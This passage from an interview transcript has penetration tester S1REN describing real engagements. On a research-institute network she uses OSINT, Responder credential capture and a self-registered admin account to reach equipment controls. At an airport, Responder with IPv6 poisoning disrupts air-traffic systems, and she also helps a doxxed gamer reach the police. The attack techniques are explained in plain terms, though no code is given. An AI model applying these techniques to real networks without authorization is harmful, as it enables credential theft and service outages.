wasn't alone on this engagement. She was part of a team, and her team had a few months to research this research institute before going on site, and that’s called open-source intelligence gathering, or OSINT, to see what public information is out there about this company. Like, maybe you start out by looking at the company on LinkedIn and you find out who the chief information officer is, and you look at their bio and what skills they list that they have. Ah, yes, the CIO says that they have ten years experience with SAP 6.2, and he’s been at this company for ten years. Very interesting. Could it be that this research institute runs SAP 6.2 internally? Very likely. So, this is the type of data that they're trying to gather in the two months leading up to this pen test so they can prepare their attack when they go and try to break into the network. The client wanted them to test as if there was an assumed breach. Imagine someone got into the network, like they put malware on some employee’s laptop or an employee went rogue, and now they're trying to attack the network from the inside. So, S1REN was going to start plugged into the inside of the network like the same level of access a regular employee would have. S1REN and her team weren't gonna go on site for this. They didn't need to. Instead, they got one of those weaponized laptops and sent it to the client. S1REN: [Music] I was internal in the network. There were officers guarding a server room… JACK: Whoa. S1REN: …just to give you an idea of the caliber, right? So, that server room contained a remote boot top. Are you familiar with that term, a boot top? JACK: Wait, forget about this boot top question. What is the deal with the guards in the server room? S1REN: There’s two armed officers outside the server room throughout the period of the engagement because that’s the most critical asset, that little remote boot top that I was on. There are two, so you could just envision two police officers that are guarding a frickin’ door that contains my operating system. JACK: Okay, wow. So, a boot top is just a laptop where you boot it up and then plug it in, and it phones back home to S1REN so that she can remotely connect into it and use it as if she’s sitting right in front of it, except it’s deep inside this research institute’s network. But armed guards watching it? For what? In case S1REN takes something out? Like, they're just going to immediately unplug it from the network or something? That’s wild. But I guess that’s the kind of stuff that makes them feel like they're protecting their network, right? And you know, when you have a highly-sensitive network, it’s real scary to hire someone from the outside to just come in and hack you if they can, because if they're successful, they're gonna see some stuff; passwords, research papers, deep secrets. Just imagine handing your phone over to a hacker and saying, yeah, go ahead. See what you can find just so that I can improve my security. You'd probably want to watch over their shoulder the whole time so you could see what was happening, too, right? So, paranoia by the client isn't that unusual when they hire penetration testers. So, the client gets the boot top, and they take it to the server room, and they plug it into their internal network and boots it up. S1REN: I’m like, okay, yeah, you know, we're green-lit here, and I’m working off of it, and I’m discovering everything that I can in terms of this configuration’s fuzzing on the side. You know, web-surface stuff. JACK: Now the fun starts. Now it’s time to hack into this network to find something that she’s not supposed to find. S1REN has sort of a standard plan on where to start. Remember your training, right? In the Offensive Security training, they say enumeration, enumeration, enumeration, which means you must find what devices are online and what ports are open before you can exploit anything, especially if you're stuck. Just look again for what is open and what you might have missed. So, from what I’ve seen every penetration test start with is a command to check what your IP is. You want to see what your IP address is and see what network you're on. This confirms that you're actually connected to an internal network, and maybe from there you want to check to see if you can access the internet, which proves that you have a path through their network to get out to the world. Okay, great. Next, you might simply listen to what devices are talking to your computer through something like tcpdump, where you can just watch ARP requests come in. This is where other computers that are on the same network as you are looking to find their way to another device, and they kinda shout out to everyone, hey, does anyone know where 1921681.1 is? What it does is it gives you an idea of what devices are on this network that you're on without even having to scan the network. You are simply listening, and yeah, computers will talk to you. So, it’s a nice covert way to map a network. But that only goes so far. Not all devices are chatty like that, so to really map a network, you run an Nmap scan. [Music] This is a safe command to run which simply asks all the computers around you, if they have any ports open, which ones are they? This is all part of the discovery phase where every pen test starts. S1REN: Discovery. So, initial is discovery, and that means we had to start learning about the internal network. What machines are online, Jack? What machines aren't online? What can I talk to and what can't I talk to? Then what languages does it speak? That is, what services are each of those machines running? So, that means open ports, like doors, right, effectively, that we can walk through, and there’s a monster on the other end. Then you ask the monster, what language do you speak so you can stop yelling at me? Then it responds, [mumbles] , and you're like, oh, okay, you speak SNTP. You speak Server Message Block. You speak Kerberos. You speak, you know, any form of active directory, right? You speak HTTP. JACK: You don't want to just go busting down doors, knocking over servers, and wrecking the place. You want to be quiet. They have a security team, and if you start tripping alarms, they might shut you down, block your IP. There are all kinds of security controls that might detect you stomping through the network and would stop you. So, you need to work off the land and be sneaky. S1REN: We got connectivity to their internal network, and I’m like, have you tossed up…? ‘Cause as soon as you get in, usually you want to start up something like Responder, and that’s an important thing. So, they threw up Responder on a pretty standard intern — it’s a standard internal tool. It’s expected to be utilized in almost every internal pen test. JACK: Yeah, Responder is a great tool to get up and running right away. What it does is it listens to see if any Windows computer is having a hard time trying to find a shared drive to connect to. If a Windows computer can't find a shared network drive, then it starts to panic and starts shouting at everyone on the network; does anyone know where this network drive is? I can't find it. Responder, well, it responds, saying, oh, that’s me. I’m the shared drive. The computer is like, thank goodness. I was looking all over for you. Please let me connect. But then Responder is like, well, before I let you connect, why don't you try logging in? The computer is like, oh yes, of course, here's my log-in token. Then Responder grabs that and saves it and then says, ah, never mind. That was not me. I was just messing with you. But now the person who was running Responder has that log-in token and may be able to use it to log into other shared drives on the network or crack the password and become that user. S1REN: Responder is an incredibly safe tool. It’s a fine and ordinary tool. JACK: So, S1REN launched it and just let it sit. It’s one of those things that might take a few hours or even a few days for something to come back, and you catch a log-in token. So, she just lets it run while going and doing other things. Servers often work on a system of trust. If anyone and everything can access it, then the attack surface is pretty big. But if there’s servers that have juicy, secret data in there, it might only be configured to talk to maybe one other server on the network. So, it’s important for S1REN to discover what other networks there are and what servers are in there to try to get over to them, and it might not be because those ones have important data, but maybe they've got access to important data. Maybe they can reach deeper into the network. So, she finds her first exploitable system. It’s an access point. She gets into it. It always feels so good to gain access to another device, even if it doesn't even have important data on it. It just feels good that you broke into something, right? From there she looks to see what vantage point this access point has to the rest of the network, and it was great. It was amazing. This access point was trusted by many more networks than she could initially see from her boot top. She left that night letting listeners run on that network to see if she could pick up some extra information about the way the network moves around, and maybe even capture a few credentials [music] or something, and just finishes the day and goes home. S1REN: I woke up and I just tasked myself to web. Find any of the web surface inside this research institution, in this organization, in their internal network. JACK: She scans the network looking for port 80 or 443 — these are ports used to surf web pages — and then takes the browser and visits each of the sites that exist on this network. Okay, there’s a router, there’s some developer web pages, and there’s some other tools and servers. She does quick checks on all these to see if there’s any default credentials that are still usable on these tools, but none have that, which is good. So far, no major findings. She keeps looking at internal URLs, and she comes across a log-in page for a website that looks like it was built in the early 2000s. It had that classic bright magenta background with those gray buttons and hyperlinks that were in bright blue. Everything was unnecessarily crammed into ugly, clunky tables. It was just plain, old HTML. There was no CSS in sight here. So, she looks around this website. It’s not clear what this site’s doing. It’s just asking if you want to log in or create an account. S1REN: It was not really well kept. I’m like, huh, what are the chances that this was programmed properly or created with security in mind? I’m like, probably pretty slim, right? I’m like, okay. I went to attempt to register a user, like to be able to log in. I noticed the error was like, no, you have to be — come from a certain specific trusted area of the network. I was like, damn it. Damn it. Then I realized, holy smokes through the roof, that’s one of the machines. One of the machines that we compromised would work here as a trusted internal domain. JACK: Okay, so if she can't register for an account on her boot top, maybe she can try it from that access point in that other network. That’s a little more tricky though, but she manages to connect to the internal website from this access point and tries to hit Register New Account. To her surprise it said, okay, what username and password do you want? So, she makes a new account there, and it accepted it. Now she’s able to log in and see what this site’s doing. S1REN: I logged into the system and I was like, oh, this is like kinda a little mill system here. I’m like, guys, check this out. I show my team and I’m like, holy smokes, we might have hit the jackpot in terms of sensitive information here. Then I’m just scrolling through it. JACK: What she’s realizing is that the account she made had administrative privileges. The site must have checked what network you were coming from, and if it’s from a highly trusted network, then they just set you up as administrator on this website. This means S1REN’s newly-made account had unrestricted access to this website, and it looked like for the most part this was a webmail server. There were users and inboxes and mail that she could read and send e-mails here. S1REN was scrolling, looking at tons of information that this administrator could see. [To S1REN] So, admin credentials on there gives you what access? You could see everyone’s inbox? S1REN: [Music] Mm-hm. Not everyone’s inbox, but a lot of people’s inbox. It was a lot. It was a lot of probably data that they really didn't want to ever keep around, 'cause it was just old, you know? It was like — it’s like legacy data that you have that you're like, oh, do I keep this or don't I keep this? As a company from a corporate perspective, do I want to keep this old data? Don't I want to keep this old data? They clearly had not thought about this, you know? This was not something they had taken into consideration. JACK: How does this one go down in your report? What grade do you give this one? S1REN: Oh, critical. JACK: This was a critical finding. S1REN: Yeah. JACK: And that’s the highest level you can put in a report, isn't it? Critical? S1REN: Yeah. It is 100% the highest level. JACK: Yeah. S1REN: So, I’m thinking, okay, fantastic. Super-duper paratrooper, ten-foot-tall silver wings. I’ve got a critical. JACK: This feels great. She found so much sensitive data on this website. Finding a critical vulnerability is what you always hope for as a pen tester. It’s that feeling that makes everything worth it, because when you go into these things, you're not sure if you're going to be helpful at all to the client, if you're gonna find anything of value. So, when you find something this big, it’s very exciting. S1REN starts screen-shotting all of this to put into her report, documenting the steps it took for her to get here, to get all this access. While collecting that evidence, she tries to see what domains are allowed to use this site. Because remember, only certain domains were allowed to access this site. Now that she’s got admin access to this, can she see a list of all the allowed domains? She finds the list. This is great. It’s a list of all their important domains. But the last one stood out. It was weird. It was like really, really weird, like a cat just walked over the keyboard and typed it out or something. Was this even a real domain on their network? S1REN: [Music] I’m thinking, what? There’s no way we would have discovered this. This is way too obfuscated. I look at it, and without question — and I’m just doing my thing, man. I copy it, I paste it to a new tab, I hit the Return key, and I log in with the same admin credentials. And in front of my very eyes I see all — and this is the moment. I felt like someone was cooking me with a microwave. This is the moment where I freaked out. JACK: When you do penetration testing for long enough, there is bound to be a moment that you'll never forget for the rest of your life. This was one of those moments for S1REN. First of all, she was entirely surprised that her credentials that she just made on this other website worked here, and she was admin on that site. So, is she gonna be admin here, too? How many other servers and devices will these credentials work on? Did she just make herself domain admin for the whole network? Usually a pen tester will sniff someone else’s credentials to get domain admin, but she just made her own account, which is now working anywhere. Amazing. Another critical finding, right? Nobody should just make up your own account and become administrator that easy, right? But the page that loaded was quite the spectacle, truly a sight to behold. Imagine suddenly becoming the overseer of the research facility, where you could see cameras of the research floor, controls of all the equipment, a list of users who can operate the machinery, a list of building names and machines, but most importantly, full control of it all; switches and knobs, drop-downs and buttons, to change or configure any of it. It was the absolute ultimate access to this highly-sensitive institute. S1REN: Moments after that log-in, I kinda realized that this was a different type of interface. Suddenly I’m looking at a full real-time, three-dimensional view of everything happening around a very specific, very sensitive piece of equipment at that facility, and I had total scope visibility. JACK: Her eyes were locked on her computer screen. Her body went cold, ice cold. She could not move. The machinery she had control over was powerful, really, really powerful. If improperly used, it could seriously injure people, a lot of people. I can't say what equipment it was to protect the client, but picture heavy, heavy equipment that requires more power than a whole city block uses. Picture a highly-sensitive machine that has really dangerous capabilities if used improperly. Picture a facility that had to get probably a thousand permits just to go into business and is probably inspected weekly by some safety inspector somewhere. The switches and buttons were all right there, ready to be pushed by her, staring at her, almost tempting her to push them just to see if they work. But S1REN didn't push a thing. She just froze, and she could not move. S1REN: Holy smokes. I just punched in credentials that I was able to forge from a webmail service, and — an internal webmail service, and a dated one at that, and they actually worked to log me in and credential me into this sensitive telemetry system. I’m like, I should not be here. It was — this is not a good place to be. This is not something you should be looking at. This is not something you should be seeing at all. It scared me out of my boots. JACK: Her mind races a mile a minute. What if a nation state actor wandered into this system and found this and turned it into a weapon? What if a hacker sold this access to some other enemy of the US? What if a ransomware group used this data as a bargaining chip? What if — what if — what if? All these worst-case scenarios started flooding into S1REN’s head. S1REN: I had this moment, this thought that went through my frickin’ head. It was, okay S1REN, you need to step away from the keyboard. You need to get up now, and you need to go outside. This is one of the most confidential research centers in this country, and you just hacked it, and you've hacked your way into it, and you need to go now. You need to go. So, I grab my cigarettes off the top of the dresser and I went outside. I’m shaking, man, sitting on a bench. JACK: I mean, if that other discovery was a 10-out-of-10 critical vulnerability, what do you even rate this one as, 1000 out of 10? With this kind of control, you could destroy their whole building in minutes. She wondered if just by clicking one of these buttons might kill someone. Her hand was still shaking as she smoked a cigarette, because what she’s feeling is kinda like seeing someone with no clothes on, right? Like, where you accidentally walk into a room not knowing that someone was changing in there. You see them and now you're the one who feels embarrassed, because you shouldn't have seen that. So, you start apologizing. Oh, I’m so sorry, I should have knocked. I saw nothing. It’s because it’s that feeling of seeing something you shouldn't have seen that can eat you up. But eventually S1REN realized something that perhaps might be a pill that’s hard to swallow for many penetration testers. Instead of feeling bad for getting into the most sensitive part of the network, seeing things that you shouldn't, this company hired her to try to find things like that. They were hoping that she would come up with some way to improve their security. S1REN: I just kept having to tell myself that. Like, I’m smoking this cigarette and I’m like, everything is fine. Everything is above the board. Everything is fine. JACK: [Music] Yeah, that’s right. Everything is fine. It’s way better for a friend to tell me your fly is down than a bully, right? She’s an ally here. She’s here to help, and she just had to remind herself that again and again in order to calm down. So, she went back inside and was extremely careful to collect the evidence for her report; screenshots and steps to duplicate this finding. She documents it all, takes one last look at the control panel. She shakes her head and goes, whoa, and logs out, closes the tab. Phew. What a rush that was. From there she just started working on her report to present it to the client. S1REN: I had provided mitigation strategies from mediations, technical standpoints to go by, technical commands to execute, photographic evidence, affected assets and end points to fully remediate the situation so that it could not be conducted again. JACK: Yeah, I mean, that’s gotta be some sort of surprise for you to show screenshots of — look, I got into the innermost sensitive part of this network. If you just start with that, they gotta be like, whoa, you should not have gotten access, but we're so glad we hired you to show us how you got access, right? S1REN: Heck yeah. Heck yeah, dude. Absolutely. No, exactly, and that’s kinda one of the joys of being a more ethical penetration tester and being able to have performed any of the jobs that I’ve performed for any of the clients or any of companies that I’ve ever worked with, is that I get to ultimately — I get to keep them safe. They're very grateful and it puts smiles on people’s faces, that they know, oh, this loophole in our system existed, and this was the scope of compromise. It could have happened if a real threat actor with bad intent that doesn't care about the law at all, right, at all — god forbid that ever happen. That’s the real problem, is if that ever actually happened, and that’s the reason we were there, to make sure that that never happened, especially at a research institution. JACK: We’re gonna take a quick ad break here, but stay with us because when we come back, S1REN is gonna tell us more adventures of her penetration testing. What I don't understand is why the airport takes security so seriously but the bus stations just don't care about security at all. I guess because the bus is on the ground, then there’s no threat of bringing liquids or weapons, and they just don't care to do a background check on every passenger, even though the bus is far more likely to get into an accident than a plane is. Anyway, airports do take security real serious, and it’s not just the TSA. The airports themselves sometimes hire penetration testers to come test the airport networks, too, because to protect an airport you have to think like an adversary. There are thousands of people who come and go through an airport every day. They're plugging in their laptops into ports on the walls, they're connecting to Wi-Fi, they're running all kinds of wireless signals. If a passenger were to take out a part of the airport’s network, it could be a real problem. It would trip so many safety alarms that it could easily cause a panic in the airport. So, one day an airport hired S1REN and her team to come pen test the airport. S1REN: This one was on site. We had a red team, and we were scoped and authorized. Everything was green-lit to conduct an internal penetration test of the security systems at this airport. JACK: S1REN works with her team to get the laptop plugged into the network and remotely connect to it. Her job here is to focus on the network. She is going to spend all her time head down in the laptop looking for security problems in the network. S1REN: [Music] I’m like, okay, yeah, you know, we're green-lit here. I’ve got connectivity to their internal network. JACK: The goal of this assessment was simply to find anything that the airport can do to improve their security, and S1REN was going to act like an adversary to see if there was anything she could get into that she wasn't supposed to. Again, this one is an assumed breach pen test. They plug the computer into the internal network where the employees usually are. So, if an attacker could get that far, what damage could they do after that? This is called defense in depth. You don't want a hard outer shell with some squishy inside. You want layers to your security so if someone gets past the hard outer shell, they should still be stopped from accessing anything else on the inside. You already know what S1REN is gonna do first. She’s gonna check the IP address of the computer she’s on to see what network she’s on, and from there she’s probably gonna fire up Responder and just quietly let it do its thing. S1REN: Responder by default — if you just run Responder, like -I for interface and you specify the interface with its default, it’s totally cool. You can even put it into a passive mode, and it’s totally fine for the most part. What isn't okay is when somebody decides that IPV 6 is what — they're just gonna toss it up to make sure that all IP solutions are covered from a TCP IP standpoint, IPV 6 and IPV 4. JACK: So, the world is running out of IP addresses, which historically was IP version 4. So, internet architects have created a new version, and it’s not IP version 5. That would just make too much sense. It’s IP version 6, and it has way more IP addresses than version 4 did. So, the world is slowly migrating to this new model. Operating systems and networking equipment have already been supporting it for a long time now, and some networks actually use it. So, it’s not a bad idea to check around to see what IPV 4 and IPV 6 devices are out there on the network and just let Responder run both versions. S1REN: So, some time had gone by for sure, and after a day or so went by, I’m sitting back working with another to monitor the situation, and effectively these two individuals on our team started something — and this was a huge learning experience, but started Responder effectively with IPV 6 poisoning. JACK: Hm. Okay, so, by default Windows has both IPV 6 and IPV 4 turned on, but most networks only use the IPV 4 standard. Not only that, but Windows actually prefers IPV 6. So, it’ll try to connect to that protocol first. [Music] Responder tries to abuse this, since when a Windows computer can't find the server it’s looking for, it’ll shout on the whole network, hey, does anyone know where this file server is? But it actually shouts in both protocols, IPV 4 and IPV 6. If there’s a server that’s configured for an IPV 4 address, it’ll respond, hey, that’s me, and everything’s fine, and it can connect to that shared drive. But it’s not fine, because Windows by default prefers IPV 6. So, it’s like, okay, I found the shared drive on IPV 4, but does anybody know what the IPV 6 address is for that server? That’s where Responder replies, ah yeah, that’s me. I’m that server. You found me. Then Responder captures the log-in token, and from there you can try to get passwords or access or whatever. So, that’s what they were running, waiting to see if they could get any log-in tokens. When suddenly someone comes blasting through the doors into the room where they're all sitting and shouts… S1REN: What’s going on here? We hear there’s a pen test happening. Stop what you're doing immediately. JACK: S1REN and her team don't know what's going on. They're like, okay, what's the problem? The airport tells them. S1REN: They’re saying our internal network is not able to communicate over file-sharing systems. [Music] It’s not — we're getting authentication issues internally from internal services that should be working and pointing to the correct records completely fine. They're not pointing to correct records, and all our systems are collapsing. JACK: Oh no. What? Your systems are collapsing? S1REN: We were kinda blown away, even us. There was a moment of about ten, fifteen minutes where it was like, is this even us or is this — did we come in during the airport’s regular scheduled maintenance, and we're just — they're having us perform during this time because that’s when their — would be least affected technically? We were questioning it and then we started getting worried that there were authentication issues and error issues. Like, dude, okay, let’s kill Responder. JACK: When they shut down Responder, that fixed it immediately. See, here's where Responder becomes dangerous. I told you that Windows turns on IPV 4 and IPV 6 by default, yeah? And that Windows prefers IPV 6 over IPV 4, yeah? And that most networks don't use IPV 6 at all, yeah? Well, when you run Responder using IPV 6, it exploits all that in the worst way. Windows will try to resolve a server name on IPV 6 and will scream real loud, does anyone have this server over IPV 6? Responder’s like, yeah, that’s me, and when Windows finds it, it’s like, oh, nice. You've got the IPV 6 version of the server. I’m going to stop using the IPV 4 version and use my preferred protocol of IPV 6 for all my connections to this network drive from now on. So, if your network is improperly configured, all the Windows machines will flip over to IPV 6 for these shared drives that Responder is saying that’s me. That’s where all the Windows machines no longer are able to talk with any of their network services. Their whole network comes screeching to a halt. S1REN: [Music] Because there was a rogue share and because of the configuration of that airport’s network, it reached out, treated it as authentic, and it shut down all air traffic communications. JACK: When that happened, the airport stopped letting planes take off. S1REN: I was scared shitless. JACK: Tell me about how you feel about this process. S1REN: Yeah, it was horrible, Jack. Jack, this was a terrible day. I have it burned and ingrained into my memory, for goodness sake. Yeah, no, it’s — it was — yeah, it was bad, man. It was really bad. JACK: There’s gotta be an ‘oh shit’ moment there, that we did this. S1REN: That ‘oh shit’ moment — let’s just say that was when people couldn't fly. You get this feeling from the inside. It’s like a thermal flush. Like, you get this — you get goosebumps on your skin. Your palms get real sweaty really quick. The back of your neck and the back — your back itself gets really hot, and every breath that you take feels like it’s in slow motion, and you're thinking, what have I done? JACK: Holy cow, they took out air traffic communication? Whew. Now, I should say that this happened years ago and it was just for one small airport. This was not part of that big outage that you saw at the end of 2026. I don't think S1REN or their team knew this is what IPV 6 poisoning was going to do if they started it up. S1REN: There’s no way that this was so poorly configured that anybody could have hopped on this network, authenticated, launched this tool, and effectively dismantled — like Jenga, just collapsed all the internal systems at an airport. JACK: This outage was actually really brief. Luckily they were screamed at real fast and they stopped Responder real fast. So, air traffic control could get back online quickly. But it was real stressful for this red team. They thought they were already being careful, but now they're like, okay, let’s take a step back and breathe. Let’s make sure to tell the client right away what our problem was and own up to it, and let’s tell them everything right away. S1REN: This was scheduled and this was authorized, and we know what the problem is and we know that we can get it remediated, and we know how to do the remediation, and it can all be done, and breathe easy. JACK: Yep. S1REN: I’ve long since learned from it, and all it’s done is made me a more effective advisor and a more effective teacher. JACK: S1REN eventually realized, you know what? This isn't so much a mistake by us, but it’s a mistake by the client. There’s nothing that would have stopped any of their employees from plugging into the network and running this tool and stopping all flights. So, the client should be real happy we found this, because now we can help them fix it and defend against this. S1REN: By their way, their remediation is to prefer IPV 4 to set and configure your systems to prefer IPV 4 over IPV 6 at any and all network solutions from shares to file-sharing services to domain controller systems, whatever it might be. JACK: The client was actually really happy to learn how they can significantly improve the security of their network. It’s good to find a weakness in the network, even if it accidentally grounded flights for a little bit, because now their network is more resilient, more hardened, and ready for the next attack. S1REN: That means that particular airport — god forbid it ever happens and a nation state decides to go after our airports — stays out of the news outlet, stays out of publicity, stays out of bad rapport or anything like that. Because of the work, we were able to prove that in that time window, this is what a threat actor could do, and this is what they will do, and they have no concern for the law, and this is how we get it remediated. JACK: But it sounds like everyone learned a lesson on this one, not just the airport. S1REN: Well, there’s the shit we fucked up, but we fucked up in such a way that it was — like Bob Ross says, like happy accidents? JACK: Yeah. S1REN: That’s probably the mental justification for everything, is it was like, yeah, this was — we don't make mistakes. We have happy accidents in security. So, we can learn from it, and we learned from it, you know? JACK: Yes. S1REN: But I guess that’s the moral of my story for anybody listening, right? That gets to the meat and potatoes of it. If you're hearing this and you think it’s cool to get domain admin in ten minutes, just because you can IPV 6 DNS poison, don't. Don’t. Don't do it. Research it. JACK: Did you stop using Responder after this? S1REN: Dude, I still use Responder. Responder is a safe tool. It’s just that if you configure Responder to work with IPV 6, it can be pretty dangerous. JACK: [Music] I love interviewing pen testers because it just sounds like such an adventure that they get to go on. It’s their job to do all this. I’ve heard such fun stories from people. Sometimes they break into the wrong network or sometimes they find threat actors active in the network using the same techniques they've used. They sometimes see things that are illegal and have to call HR to report what they see. It’s a wild job. You never know what you're gonna find when you go lurking deep into the depths of a client’s network. So, I asked S1REN if there was any engagement that you went on where you were exploring the network and you found something that totally knocked you off course and made you reevaluate your whole objective. S1REN: Can I pause for a moment? This is the only time I really have to pause. JACK: The thing about S1REN is that a lot of her stories have impacted her quite emotionally, and it’s hard to let some of that stuff go. S1REN: Because it was a very stressful time. JACK: I know. This is — I’m asking you to tell me the story about the worst day of your life, basically. I’m sorry to relive it with you. That’s… S1REN: Jack, you're killing me here, Jack. You're killing me, Jack. [Laughs] This was horrible stuff. JACK: Okay, I’ll set this one up for you. For this engagement she was hired by a video game developer. S1REN: Their customers, their gamers, their fan base, their community was getting hacked via their game if they used these cheats. So, they put out PSAs or whatever to be like, don't use hacks obligatory in our video game, right? But they needed more than that, right? They knew that we need to hire penetration testers to find out how they're doing it, to replicate it, to bring it back to us, right? So, that was part of the job as well. What does that mean? Is that means I gotta find the people. JACK: Okay, interesting assignment, right? Users of this video game are getting infected by malware if they use certain cheats in the game. So, how do these cheats work, and what is being exploited to infect players with malware? Perhaps if they can patch the cheat, then users will stop installing them and stop getting infected, or maybe they could just tell people what to look out for so they stop getting infected. So, S1REN was getting prepared to do this assessment. But before she was even given access to the code or the network or the back end, she wanted to learn about how the players and cheaters and hacks are all used in this game. So, she finds a Discord server where the players of this game hang out. S1REN threw herself into the very chat rooms where the hackers were sharing cheats laced with malware, the source of the problems. This wasn't like any of the other pen tests that she had done before, because now she was up close watching hackers, hoping they wouldn't spot her. S1REN: I’m a hacker. I’m a hacker. I’m an intruder, right? So, I’m like, okay, let’s see what hackers are making. I snoop around in the Discord for many weeks, just being silent. I changed my profile picture. I think I changed my profile picture and my handle to just something that might seem like a teenager had made it, kind of a thing; just like a picture of a cat and some xx super cool whatever I was. They had no idea who I was in the server. JACK: Of course she discovers that there’s a lot of young kids in this Discord chat room. Mostly these are teenagers here, but some kids are like as young as ten years old. At least, that’s what they say they are. It takes a while for her to learn the game lingo. There’s a lot of abbreviations and terms that she doesn't know, and doesn't even know how to spot the cheats at first. She’s also playing the game to get a sense of what this world is like. Eventually her eyes adjust to this game, and she starts seeing who’s part of the cheating community in the game. S1REN: But there were so many people in it because everybody wanted hacks for this virtual reality game with this in-game currency, namely all these kids. So, I’m snooping in this server for weeks and going through there, reading through all the messages, and buried in there I found a thread. [Music] This is the story of the thread that I wish I hadn't found. JACK: She hasn't even gotten into the game’s network yet, and already she’s seeing things that she wish she hadn't seen. S1REN’s eyes are fixed on the screen. I think the gist of the thread was that someone was showing off how much in-game currency they had earned through cheating. It was a screenshot of their in-game money, and it was a lot. Another player was really upset at him for having that much money, and eventually that argument boiled over. Deep into the thread, S1REN saw a threat, a death threat from one player to another. Now, this isn't S1REN’s first day on the internet or on Discord, for that matter. Unfortunately threats are extremely common online, even death threats, and they get flung around right and left, especially in games where you're fighting and killing other players, right? So, saying that I’m gonna kill you in a game where we're actually trying to kill each other, that’s not exactly a death threat. But something about the language here seemed extra aggressive and very serious for S1REN. The person who posted the death threat also posted a link for more information. S1REN clicked the link. S1REN: They’d dug up a person’s real-world details. They were doxxing, of course, like actual doxxing, real-world details, and posted them, the kinda thing that’s meant to make a threat and feel like it could reach someone’s front door. JACK: S1REN looks at the dox. The kid was nineteen years old, and this scared him. S1REN saw there was suddenly a dog pile of people hating on this kid, and he was just trying to defend himself, and it wasn't going well. Then someone posted a photo of this kid’s family members. They blurred all the faces, but there was a message; we're coming for you. There will be no safe place for you to hide. S1REN: And I was like, holy shit. Okay, holy shit. JACK: There were more things posted which if I were him, I’d feel like this threat is right at my door. The stakes had changed. S1REN: It wasn't like a machine or a network or some box of silicone that contained confidential information or whatever. It wasn't around — my head had gone — been spun 'cause it wasn’t even just about a schedule anymore. It was about a person. It was about a human being and their wellbeing. What I’ll say is that it had crossed every line. It had stopped being about a game entirely, and it turned into a targeted real-world harassment aimed at a specific person who had done nothing to deserve any of it. This was a person in their game who was being targeted — and I want to remind the audience — over video game currency. Like, it’s not even fucking real. It’s not even real. JACK: What exactly made the people pile on? They're not just saying, hey, you've got a lot of gold; I want that gold. He must have done something to… S1REN: Dude, they — no, they were. Dude, it was a community of these people, and it literally was that petty. JACK: Just, here, look at my bags. Oh my god, fuck you, you're gonna die. S1REN: Yeah. JACK: That’s it? S1REN: Yeah. JACK: ‘Cause that’s ridiculous. I thought this guy was doing some trolling, getting people a bunch of upset, and then he was doing more trolling and more trolling, and then crashing servers… S1REN: No. JACK: …or doing something, and then it’s like… S1REN: It was more juvenile in the sense that it was juvenile or potentially juveniles, potentially, that had no real sense of right and wrong or were not raised properly, and they thought that they could get away with anything. JACK: [Music] Forget the assignment to find vulnerabilities in a video game. She found a vulnerability in one of the players, and she wanted to help him. So, she messaged him. S1REN: I was like, you know, here's my credentials. I’m not out to get you. I’m here to help you. Could we just hop into a call, a voice call? He had to build up some courage. This young boy had to build up some courage. He was nineteen years old, okay? I got into a call with him and I said, you know, hi, my name is S1REN. I’ve been following kinda the drama that’s obviously surrounding you. I want to let you know that you're in good hands now. You're in safe hands, and you don't need to be fearing for your life. He’s like, well, it’s already too late for that. His voice is quivering, right? He’s shaky, he’s quivering. I’m thinking, this poor kid. So, he’s like, okay, so you don't break the law. I’m like, exactly. Right? I don't break the law. I abide by the law to the letter, and I’m working for the company for the game that you play to audit their security, and I happened upon your situation by circumstance, and that means I’m concerned for your safety. I just want to make sure you're fine. He’s like, I’ve got pizzas being delivered with names of my friends and family on them. JACK: Holy moly, pizzas are getting delivered to his house. I mean, what would you do if you were in S1REN’s situation? It reminds me of that time when I was driving to work and I saw a dog running across the street. So, I stopped my car and tried to catch it, and I helped it get home safely, but it resulted in me being two hours late to work, and I got yelled at at work for not being on time. S1REN’s job was not to help players like this. It’s to help them not get malware. But she just couldn't help herself. She felt concerned for him, so she forgets about the assignment she’s on, and she just focuses on helping this kid more. S1REN: In my head in the conversation — let’s deescalate, deescalate, deescalate. I’m like, look, I’m one of the good guys. I don't — I’m like a moral hacker, like a white hat. I don't want to hurt you. I’d like to keep you safe and I’d like to get you in the right hands. I’m like, hold everything. Dial 911. When the police arrive and a police report has been filed, you're in the police officers’ hands. Back up everything you can to an external drive as it is. Then army format your computer four times and don't install the game and don't associate with these people and just block them. Create a new account on Discord. He’s like, okay. He went and he did these things, and he came back. He’s like, alright, I’m in a better place. I’m like, good. I’m like, have you contacted the police? He’s like, I contacted the police. I called the police. I’m like, good. When they get to your door, just describe to them everything that you've told me, that there is this group of threat actors that have effectively acquired your personal information, have issued death threats, and that you're scared for your safety, right? I was unlucky enough to come across this story, and maybe I shouldn't say unlucky because I was lucky enough in the sense that it could have saved a life. By getting that stuff reported, taking all of that information; usernames, handles, potential phone numbers of perpetrators, so on and so forth, and getting that over to the authorities, it could have protected them because they were scared shitless. JACK: S1REN worked with the mods in Discord and the game development company to try to get people making these threats banned, remove the posts about doxxing, and close down the threads in the chats that had any information like that. But after that, she didn't hear from that kid again. She only hopes she helped him get safe and hopes he learned that the internet is a cruel place sometimes and best to keep your opsec as tight as you can, because you never know when a chat room full of juveniles is going to suddenly dog pile on you. S1REN is really no stranger to Discord. She has consistently been present in the Offensive Security Discord, the one that developed Kali Linux and created the OSCP exam, the very one she worked her tail off to get when she was first starting out. As she grew and became quite a talented hacker, she would hang out in the Offensive Security Discord and help anyone who had questions about hacking techniques, and there’s a little spot in the chat room for VC, or voice chat, and she would go there and hang out and turn on her mic and just say, hey, if anybody has any questions about hacking, come talk with me. S1REN: They’re hackers at the end of the day, and people were a bit nervous and shy about hopping in one of the most large and prominent Discords in the OffSec space, if not the largest, and being like, let’s talk about anything. JACK: She liked helping and teaching, and since nobody was willing to talk with her on voice chat, she came up with a plan. What if she got on voice chat and she shared her screen so everyone could see what she was working on, and she just demonstrated how she could complete hacking challenges or puzzles? Like a live hacking demonstration right there in the Offensive Security Discord. So, she started streaming in Discord, showing off how she can hack into vulnerable machines, start to finish. There were other training sessions out there like Hack the Box and different write-ups, but there wasn't anything in the Offensive Security Discord specifically. So, she felt like this place could use something like this since a lot of people are here studying for their exam. Initially there weren't a whole lot of people watching, maybe five, ten max. But that snowballed. The more she showed up, the more people would watch, and eventually she got fifty people watching, and eventually that grew to hit the server limit for how many people were allowed in the voice chat. S1REN: They were all watching me on screen stream how to hack into these machines. I realized like, holy smokes, there’s a lot of people here. [On Discord] Okay everybody, we should be live now. Hello and welcome to another stream with Offensive Security. I am S1REN and I will be your host today. JACK: Like her pen-testing operations, she did it all from the comfort of her home. S1REN: [On 